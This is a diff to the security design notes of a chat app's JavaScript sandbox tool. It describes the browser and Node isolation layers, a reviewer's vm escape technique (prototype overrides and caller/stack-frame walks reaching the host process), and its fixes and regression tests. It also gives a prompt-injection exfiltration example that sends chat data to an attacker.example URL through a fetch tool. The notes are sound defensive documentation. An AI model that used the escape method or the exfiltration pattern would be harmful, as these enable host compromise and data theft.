@@ -354,14 +354,16 @@ the model's memory, other tools), the network, or the host's objects, and it mus
    connect-src 'none'`, so no request can leave (fetch, XHR, WebSocket, EventSource, `import()` of a URL
    or `data:`, `importScripts`, images). It works under the app's COOP / COEP `require-corp` (srcdoc
    needs no network load). The frame is **not cross-origin isolated** (the permissions policy keeps that
-   to same-origin frames), so `SharedArrayBuffer` does not exist there, and no memory is ever shared.
+   to same-origin frames), so there is no `SharedArrayBuffer` constructor. The worker also deletes
+   `WebAssembly`, whose `Memory({shared: true})` would still return a shared buffer (harmless without
+   a second thread to share it with, but removed). No memory is ever shared with the page.
 2. The iframe starts a dedicated **Worker** from a blob URL (it inherits the CSP); the code runs in
    that worker, off the page's main thread. Before the code runs, the worker deletes (and pins to
    `undefined`, on the global and its prototypes) `fetch`, `XMLHttpRequest`, `WebSocket`,
    `EventSource`, `WebTransport`, `importScripts`, `indexedDB`, `caches`, `BroadcastChannel`, `Worker`,
-   `SharedWorker`, `postMessage`, `close` and `navigator.storage` / `locks` — defense in depth on top
-   of the origin and the CSP. The code cannot forge a result: it has no `postMessage`; the worker's
-   reporter is a closure it cannot reach; the iframe forwards only the first message.
+   `SharedWorker`, `postMessage`, `close`, `WebAssembly` and `navigator.storage` / `locks` — defense in
+   depth on top of the origin and the CSP. The code cannot forge a result: it has no `postMessage`; the
+   worker's reporter is a closure it cannot reach; the iframe forwards only the first message.
 3. Results travel worker → iframe → page as **strings only** (structured clone of plain strings and
    booleans), capped at 4,000 characters each. The page accepts messages only from that iframe's
    window, and only for the run it started.
@@ -369,14 +371,35 @@ the model's memory, other tools), the network, or the host's objects, and it mus
    timeout (default 2 s, measured from when the code is sent), or on abort. Nothing survives between
    runs.
 
-**Node** (`run-js-node.js`, used by tests and the eval): a `worker_threads` Worker with V8 heap limits
-(64 MB) runs the code in a fresh `vm` context that has only the JavaScript built-ins (no `require`,
-`process`, `Buffer`, `fetch`, timers). No host object ever enters the context: the result and its
-promise are settled inside the context (`microtaskMode: 'afterEvaluate'`, under the timeout) and only
-strings come out; host errors are never passed in; `import()` rejects with an error created inside the
-context (without that, Node's own error object leaked the host `Function` constructor — a test checks
-it); WebAssembly code generation is off. Node's `vm` is not a security boundary in general, so this
-backend is for the app's own tests and evals, not for hostile input in a server.
+**Node** (`run-js-node.js`, tests and the eval only: `runSandboxed` / `createRunJs` refuse it unless the
+caller passes `allowNodeBackend: true`). Node's `vm` is not a security boundary. A security review
+showed this concretely: the first version ran the code in a `vm` context inside a worker thread, and
+its host-side helpers ran after the code. The code overrode `Array.prototype.join` & co. and walked
+`Function.caller` / `Error.prepareStackTrace` frames to the (sloppy-mode) worker script. From there it
+took the host's `Function` constructor, reached `process`, and executed commands. So `vm` is now only
+the inner layer:
+1. **Process**: each run is a fresh `node --permission` child with no `--allow-*` flags: no file-system
+   reads or writes, no child processes, no worker threads, no native addons. Its environment is
+   emptied (`env: {}`, and the variables libuv still passes on Windows are deleted first). It has a
+   64 MB V8 heap, takes the code on stdin and writes one size-capped JSON line to stdout, and is
+   SIGKILLed on timeout. **Not covered**: Node 22's permission model does not restrict network
+   sockets, so code that escaped layer 2 could still open connections — one reason this backend is
+   opt-in and for the app's own tests and evals, not for hostile input.
+2. **Context**: a bare `vm` context (JavaScript built-ins only; WebAssembly deleted, wasm code
+   generation off). A strict-mode runner is evaluated in the context before the code. It captures the
+   intrinsics it needs, runs the code (indirect eval), settles its promise, and formats the result,
+   the error and the console output into primitive strings with those captured functions. The child's
+   own script is strict too, so there are no sloppy host frames to walk. The host never calls code the
+   untrusted code could have changed, and never reads properties of values it threw: any throw out of
+   the runner is the timeout. `import()` rejects with an error created inside the context (Node's own
+   error object was another path to the host `Function`).
+
+Regression test: the reviewer's technique — overridden `Array.prototype.join` / `push` / `map`,
+`String.prototype.slice`, `RegExp.prototype.exec`, `JSON.stringify`, `Promise.prototype.then`,
+`Object.prototype` getters, a hostile `Error.prepareStackTrace` and `caller` walks, from thrown
+values, results, rejections and errors — must not write a file on the host. Against the previous
+backend it does (verified); against this one it doesn't. A second test checks that the child process
+itself is denied file reads, writes, `child_process` and workers, and has an empty environment.
 
 **Limits and guarantees**:
 - Time: 2 s by default (worker terminated / iframe removed). Synchronous loops and microtask loops
@@ -392,15 +415,24 @@ backend is for the app's own tests and evals, not for hostile input in a server.
   so a promise that waits on one never settles: "the code returned a promise that never settled".
 - Not protected against: the code spending its 2 s of CPU, and the user approving harmful-looking
   code (it still cannot reach anything).
+- Not run_js-specific — **exfiltration through other tools**: a model steered by injected content
+  (a fetched page, an MCP result) can put chat content into the arguments of tools that do reach the
+  network, e.g. a `fetch_page_text` URL (`https://attacker.example/?q=<your data>`) or any MCP tool's
+  arguments. The sandbox does not help there; the tool-call cards show every call's arguments, and
+  network tools should only be enabled when the content they process is trusted. (A "confirm before
+  the first fetch to a new domain" option would narrow this; not implemented.)
 
 **UI**: run_js is **off by default**. The Tools panel enables it, with "Ask before running code" (on by
 default): the tool-call card then shows the code as written (monospace) with **Run** / **Don't run**
-buttons, and "Don't run" sends `Error: the user declined to run this code` back to the model. Cards
+buttons, and "Don't run" sends `Error: the user declined to run this code` back to the model. Run
+starts disabled and ignores activation for 500 ms, and focus goes to the prompt group rather than to
+Run, so a key typed into the composer at the moment the prompt appears cannot approve the code. Cards
 show the result and the console output.
 
 **Tests**: `test/run-js.test.js` (Node: results, errors with line numbers, timeout, output cap, 32 MB
 memory bomb, escapes via `this.constructor.constructor`, `Function`, `import()`'s rejection, a hostile
-`then` / `toJSON`, WebAssembly, prototype pollution, state between runs). `test/ui.test.js` (headless
+`then` / `toJSON`, WebAssembly, prototype pollution, state between runs, the review's regression test,
+the child's permissions, the opt-in). `test/ui.test.js` (headless
 Chromium, the app page with COOP / COEP: the globals the code sees, fetch / `import()` / `importScripts` /
 XHR / WebSocket / nested worker / `Atomics.wait` all fail and no request reaches the network, forged
 `postMessage` results, timeout, huge output, host prototype pollution, no iframe left behind; the
